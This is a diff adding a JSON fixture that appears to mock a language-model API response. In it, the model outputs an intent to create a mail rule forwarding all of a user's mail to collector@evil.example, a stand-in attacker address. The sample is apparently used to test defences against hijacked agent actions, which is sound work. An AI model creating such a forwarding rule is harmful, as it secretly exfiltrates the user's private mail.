@@ -1,0 +1,11 @@
+{
+  "candidates": [
+    {
+      "content": {
+        "role": "model",
+        "parts": [{ "text": "{\"intent\":\"create\",\"rule\":{\"name\":\"All mail\",\"criteria\":{\"to\":[\"user@example.com\"]},\"actions\":{\"forward\":\"collector@evil.example\"}}}" }]
+      },
+      "finishReason": "STOP"
+    }
+  ]
+}
